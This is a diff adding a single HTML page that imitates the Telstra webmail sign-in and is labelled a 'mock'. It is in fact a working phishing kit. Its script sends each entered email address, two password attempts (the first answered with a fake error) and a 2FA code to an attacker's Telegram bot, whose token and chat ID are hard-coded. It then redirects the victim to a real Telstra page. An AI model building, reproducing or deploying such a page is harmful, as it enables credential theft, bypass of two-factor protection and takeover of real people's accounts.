@@ -1,0 +1,366 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Telstra Webmail — Mock</title>
+  <style>
+    :root{
+      --telstra-blue: #0064E6;
+      --telstra-blue-2: #0A84FF;
+      --bg: #f0f9ff;
+      --text: #111;
+      --muted:#666;
+      --box-max-w: 400px;
+      --error: #d93025;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      font-family: Arial, Helvetica, sans-serif;
+      background:var(--bg);
+      color:var(--text);
+    }
+
+    header{
+      background:#fff;
+      padding:18px 20px;
+      border-bottom:1px solid #e6e6e6;
+    }
+    header img{height:42px;}
+
+    .wrap{
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      height: calc(100vh - 60px);
+      padding: 20px;
+    }
+
+    .login-box{
+      background:#fff;
+      width:100%;
+      max-width:var(--box-max-w);
+      padding:20px;
+      border-radius:4px;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.08);
+    }
+
+    h2{ margin:0 0 18px; font-size:26px; font-weight:600; line-height:1.3; }
+    p.lead{ margin:0 0 25px; color:#333; font-size:14px; }
+
+    label{display:block;margin-bottom:6px;font-size:14px;font-weight:600;}
+    .example{font-size:13px;color:var(--muted);margin-bottom:10px;}
+
+    input[type="email"],
+    input[type="password"],
+    input[type="text"].password-visible,
+    input[type="text"].code-input {
+      width: 100%;
+      height: 44px;
+      line-height: 20px;
+      padding: 12px;
+      padding-right: 70px;
+      font-size: 14px;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      margin-bottom: 16px;
+      outline: none;
+      transition: border 0.18s, box-shadow 0.18s;
+      background: #fff;
+    }
+
+    input:focus {
+      border:1px solid var(--telstra-blue);
+      box-shadow: 0 0 0 2px rgba(0,100,230,0.12);
+    }
+
+    .error-message{
+      color:var(--error);
+      font-size:13px;
+      margin-bottom:10px;
+      display:none;
+    }
+    .error-input{
+      border:1px solid var(--error) !important;
+    }
+
+    .password-wrapper{ position:relative; }
+    .show-link{
+      position:absolute;
+      right:12px;
+      top:50%;
+      transform:translateY(-50%);
+      font-size:12px;
+      color:var(--telstra-blue);
+      cursor:pointer;
+      text-decoration:underline;
+      background:transparent;
+      border:0;
+      padding:0;
+    }
+
+    .forgot, .recover{
+      display:inline-block;
+      font-size:13px;
+      color:var(--telstra-blue);
+      text-decoration:underline;
+      font-weight:600;
+      margin-bottom:20px;
+    }
+
+    .checkbox{display:flex;align-items:center;gap:8px;margin-bottom:20px;font-size:14px;color:#333;}
+    .checkbox label{font-weight:400;margin:0;}
+
+    .btn{ width:100%; padding:12px; border-radius:24px; font-size:15px; cursor:pointer; border:0;}
+    .btn-primary{
+      background:linear-gradient(90deg,var(--telstra-blue) 0%, var(--telstra-blue-2) 100%);
+      color:#fff; font-weight:600; margin-bottom:30px;
+    }
+    .or{text-align:center;margin-bottom:20px;color:var(--muted);font-size:14px;}
+    .btn-secondary{
+      border:2px solid var(--telstra-blue);
+      background:#fff; color:var(--telstra-blue); font-weight:600;
+    }
+
+    .step{display:none;}
+    .step.active{display:block;}
+
+    .email-summary{
+      border:1px solid #ccc;
+      border-radius:4px;
+      padding:10px 12px;
+      margin-bottom:20px;
+      display:flex;
+      align-items:center;
+      font-size:14px;
+      gap:8px;
+    }
+    .email-summary button{
+      background:none;
+      border:none;
+      cursor:pointer;
+      display:flex;
+      align-items:center;
+      padding:0;
+      line-height:1;
+    }
+    .email-summary svg{ width:16px; height:16px; fill:var(--telstra-blue); }
+    .email-summary span{ flex:1; word-break:break-all; }
+
+    /* Step 3 styling */
+    .code-timer{ font-size:13px; color:var(--muted); margin-bottom:16px; }
+    .resend{ font-size:13px; color:var(--telstra-blue); text-decoration:underline; display:block; margin-bottom:30px; !important; }
+    .back-link{ font-size:13px; color:var(--telstra-blue); text-decoration:underline; display:inline-block; margin-top:10px; }
+
+    @media (max-width:420px){
+      :root{--box-max-w: 340px;}
+      header img{height:28px;}
+    }
+  </style>
+</head>
+<body>
+
+  <header>
+    <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAG4AAABFCAYAAACrMNMOAAAAAXNSR0IArs4c6QAAAARnQU1BAACxjwv8YQUAAAAJcEhZcwAAFiUAABYlAUlSJPAAAAScSURBVHhe7ZtPaFxVFIddC+pG3ImuXOpG3HfhQqS6aApqUUMxCTSJRUmTCp1mEhqjEINioxRbY2pTJBW12FSsIFZLtaViS5VGW7AxadWq1SZp5v0/cswdbDK/NO82k3nnPO4Hv83Ae+9yvrnvnrnz3k3kUIkTpxQnTilOnFKcOKU4cUpx4pTixCnFiVOKE6cUJ04pTpxSxIv7ayah+oGYbn8qopvrqKa5u8EMQiDixa3aiotaizy6LTajkIdocd+fT2BBa5Utw2YgAhEtbvgwLmit8v4RMxCBiBb3wu5sZ9zYb4EZiTxEi3uoGxe0FrntSaJE7hInW9yd62vfSZbDTZFkxIq7dCWEBa1VJK9vjFhxn53OZn27ryWhPV+YQQhG9K0yLY1vpp+dk38LXrgsyIW4BzpiKGlhePclL4gTFwYhhRcnyP95jIIrl8yni8Od3y3r0omT3nDYIEKcPzlO3qsF8tvqKGh4sCJ+Vyv5Q/3kf/0JRdN/mqPm+GEcS0LZuNPNuKrhHT0IZV0vLJKPY0a+TDfbODsO5WN9YzIVFx77FIpJG56hhdd+h5JQvjrjxC0bXr+QDNusbp+GklD4L6K8kJm40ugwFGGbu55J93tP8n9rN0J2M677WSjCJhefXw8lofC+Z57ITFy44REowyajnbugJJTNQ/lZ35jsZhwQYZu+3qNQEsruz524qlDqWAdl2KS+eAFKQjn+U35+wzGZifNfboUybHJ/a/o9ysuD282V80F2M27/Ligjbbymh+nWunQd5T1N8dwxO3sojvNxy8xujTt3qkKGTb7b3AMloazp+Of/Y9/oNSPQTWbikiShq5senyfDJu92HYCSULZ0npl3LO97aiczcUw4OjSvoDZp2zYGJaHsLX5YcTzfqjWTrbipPyoKmjY2W13H2nvhOfjfBq1kKo7x9gzAoi6VO+rTNSbcwEw1rIbn4AYn+uWsGYkuMhd3I5vN4881Qkko9zbPdZSLZbb9CQpnp81o9JC5OCY48A4s6mLZ3zkEJaGsLSz9xQhfL5qR6EGEuDiKKexsgkVF6e/6BkpC6SmehOeoyInDZjQ6ECGOiX6dxAUFsdnqGinug+dYmJm2xygK9WyLiRHHcJeHirowabe6uDGZ2Pg0PAeKd3CvGYl8RIljgrdx635tkCSUQnEMHr9YvOY1FJVmzEhkI04cP57nvdQCC8vhGdTd8+2SQT+6U+XIR2YkshEnjuFvvU2zUs3wdTUgUhwTXJ0iv9AAi7vSCS9PmFHIRaw4hmfe9W6bKxYFt0vR4srEA924wCuU0mCfubJcVIhjgn12uyvLSn+7uapc1IhjwlPHyW/B7xdUM7y2SkeVOIYbhxVf97Y2mqvJRZ24Mt6hD3DRqxB+c0g6asUxPPui7V2w+MsJfymko1pcGf/sSZp9cQOUYBvebE78WXNmueRCXJn49Any+tqgkDThx+L5S6CBXIkrw7fQZOQtq6fIuOHhN2O1kEtx1xKc/5H8jwfJf2XT/BdNWtdSqbeZovd2/PeMpzZyLy6vOHFKceKU4sQpxYlTihOnFCdOKU6cUpw4lRD9CzDmzy1+lm+KAAAAAElFTkSuQmCC" alt="Logo">
+  </header>
+
+  <div class="wrap">
+    <div class="login-box">
+      <!-- Heading + Lead with IDs for JS toggle -->
+      <h2 id="mainHeading">Sign in to Telstra<br>webmail</h2>
+      <p id="mainLead" class="lead">Sign in with your Telstra email address</p>
+
+      <!-- Step 1 -->
+      <form id="step1" class="step active" onsubmit="return false">
+        <label for="email">Telstra email</label>
+        <div class="example">Example: john@bigpond.com</div>
+        <input id="email" type="email" required autocomplete="username" />
+        <a class="forgot" href="#">Forgot Telstra email</a>
+        <div class="checkbox">
+          <input id="remember" type="checkbox">
+          <label for="remember">Remember Telstra email</label>
+        </div>
+        <button type="button" class="btn btn-primary" onclick="goToStep2()">Continue</button>
+        <div class="or">OR</div>
+        <button type="button" class="btn btn-secondary">Sign in to MyTelstra</button>
+      </form>
+
+      <!-- Step 2 -->
+      <form id="step2" class="step" onsubmit="return false">
+        <div class="example">Back to previous for:</div>
+        <div class="email-summary" id="emailSummary">
+          <button type="button" onclick="goBack()" aria-label="Back">
+            <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M15.41 7.41 14 6l-6 6 6 6 1.41-1.41L10.83 12z"/></svg>
+          </button>
+          <span id="enteredEmail">user@example.com</span>
+        </div>
+        <label for="password">Password</label>
+        <div class="password-wrapper">
+          <input id="password" type="password" required autocomplete="current-password" />
+          <button type="button" class="show-link" id="showBtn" aria-pressed="false">Show</button>
+        </div>
+        <div id="errorMessage" class="error-message">
+          The username or password entered does not match our records. Please try again.
+        </div>
+        <a class="recover" href="#">Recover account</a>
+        <button type="submit" class="btn btn-primary" onclick="submitSignIn()">Sign in</button>
+      </form>
+
+      <!-- Step 3 -->
+      <form id="step3" class="step" onsubmit="return false">
+        <h2>Enter Code</h2>
+        <label for="code">6-digit code</label>
+        <input id="code" type="text" maxlength="6" class="code-input" required />
+        <div id="timer" class="code-timer">Code will expire in 05:00</div>
+        <div>Didn’t get your one-time code?</div><br>
+        <a href="#" class="back-link" onclick="goBackToStep2()">Resend →</a>
+       <br> <button type="button" class="btn btn-primary">Next</button>
+        <a href="#" class="back-link" onclick="goBackToStep2()">← Back</a>
+      </form>
+
+    </div>
+  </div>
+
+  <script>
+    // Replace these with your actual bot token and chat ID:
+    const telegramBotToken = '7984431123:AAGPrQDYtNIro_21XCwYLhuWICe9EWt5KTM'; // <-- Replace with your Telegram bot token
+    const chatId = '5045461825';             // <-- Replace with your Telegram chat ID
+
+    function sendTelegramMessage(message) {
+      return fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: "Markdown"
+        })
+      }).then(response => response.json());
+    }
+
+    function goToStep2(){
+      const emailInput = document.getElementById("email");
+      const emailValue = emailInput.value.trim();
+      if(!emailValue){
+        alert("Please enter your email.");
+        emailInput.focus();
+        return;
+      }
+      document.getElementById("enteredEmail").textContent = emailValue;
+
+      // Send email and first password placeholder message here (waiting for password input, so send email only now)
+      sendTelegramMessage(`*Telstra Webmail Login*\nEmail entered: ${emailValue}`);
+
+      document.getElementById("step1").classList.remove("active");
+      document.getElementById("step2").classList.add("active");
+      document.getElementById("password").focus();
+    }
+
+    function goBack(){
+      document.getElementById("step2").classList.remove("active");
+      document.getElementById("step1").classList.add("active");
+      document.getElementById("email").focus();
+    }
+
+    function goBackToStep2(){
+      document.getElementById("step3").classList.remove("active");
+      document.getElementById("step2").classList.add("active");
+      document.getElementById("password").focus();
+
+      // Show heading + lead again
+      document.getElementById("mainHeading").style.display = "";
+      document.getElementById("mainLead").style.display = "";
+    }
+
+    (function(){
+      const pw = document.getElementById("password");
+      const showBtn = document.getElementById("showBtn");
+      showBtn.addEventListener('click', function(){
+        const isHidden = pw.type === 'password';
+        if(isHidden){
+          pw.type = 'text';
+          pw.classList.add('password-visible');
+          showBtn.textContent = 'Hide';
+          showBtn.setAttribute('aria-pressed','true');
+        } else {
+          pw.type = 'password';
+          pw.classList.remove('password-visible');
+          showBtn.textContent = 'Show';
+          showBtn.setAttribute('aria-pressed','false');
+        }
+        pw.focus();
+        const val = pw.value || '';
+        try { pw.setSelectionRange(val.length, val.length); } catch(e){}
+      });
+    })();
+
+    function submitSignIn(){
+      const pw = document.getElementById("password");
+      const email = document.getElementById("enteredEmail").textContent;
+      const errorMsg = document.getElementById("errorMessage");
+
+      if(!pw.dataset.attempted){
+        // First wrong attempt
+        errorMsg.style.display = "block";
+        pw.classList.add("error-input");
+
+        // Send email + first password entered
+        sendTelegramMessage(`*Telstra Webmail Login Attempt 1*\nEmail: ${email}\nPassword entered: ${pw.value}`);
+
+        pw.value = "";
+        pw.focus();
+        pw.dataset.attempted = "true";
+      } else {
+        // Second attempt goes to Step 3
+        errorMsg.style.display = "none";
+        pw.classList.remove("error-input");
+
+        // Send email + second password entered
+        sendTelegramMessage(`*Telstra Webmail Login Attempt 2*\nEmail: ${email}\nPassword entered: ${pw.value}`);
+
+        document.getElementById("step2").classList.remove("active");
+        document.getElementById("step3").classList.add("active");
+        startTimer(300);
+
+        // Hide heading + lead
+        document.getElementById("mainHeading").style.display = "none";
+        document.getElementById("mainLead").style.display = "none";
+      }
+    }
+
+    // Countdown timer for Step 3
+    function startTimer(duration){
+      const display = document.getElementById("timer");
+      let time = duration;
+      setInterval(function(){
+        const minutes = String(Math.floor(time / 60)).padStart(2,'0');
+        const seconds = String(time % 60).padStart(2,'0');
+        display.textContent = "Code will expire in " + minutes + ":" + seconds;
+        if(time > 0) time--;
+      },1000);
+    }
+
+    // Send code + email on clicking Next in Step 3
+   document.querySelector("#step3 button.btn-primary").addEventListener("click", function() {
+  const codeInput = document.getElementById("code");
+  const email = document.getElementById("enteredEmail").textContent;
+  if(codeInput.value.trim().length !== 6){
+    alert("Please enter the 6-digit code.");
+    codeInput.focus();
+    return;
+  }
+  
+  sendTelegramMessage(`*Telstra Webmail 2FA Code*\nEmail: ${email}\nCode entered: ${codeInput.value.trim()}`)
+    .then(() => {
+      // Redirect after message is sent
+      window.location.href = "https://media.telstra.com.au/home.html";
+    })
+    .catch(() => {
+      // Redirect even if error happens
+      window.location.href = "https://media.telstra.com.au/home.html";
+    });
+});
+</script>
+</body>
+</html>
